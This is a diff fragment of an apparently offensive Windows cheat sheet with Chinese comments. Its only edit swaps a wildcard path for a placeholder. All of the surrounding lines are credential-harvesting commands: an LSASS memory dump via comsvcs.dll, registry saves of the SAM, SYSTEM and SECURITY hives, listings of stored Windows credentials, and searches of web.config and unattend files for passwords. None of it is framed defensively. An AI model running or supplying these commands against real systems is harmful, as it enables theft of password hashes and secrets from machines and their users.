@@ -82,7 +82,7 @@ rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).Id C:
 reg save HKLM\SAM C:\Windows\Temp\sam.hiv & reg save HKLM\SYSTEM C:\Windows\Temp\sys.hiv & reg save HKLM\SECURITY C:\Windows\Temp\sec.hiv
 # 已存凭据
 cmdkey /list; vaultcmd /listcreds:"Windows Credentials"
-dir C:\Users\*\AppData\Roaming\Microsoft\Credentials
+dir C:\Users\<USER>\AppData\Roaming\Microsoft\Credentials
 # 配置文件与 web.config 连接串
 findstr /si /c:"connectionString" /c:"password" C:\inetpub\wwwroot\*.config
 Get-ChildItem C:\ -Recurse -Include unattend.xml,unattend.txt,sysprep.inf -ErrorAction SilentlyContinue
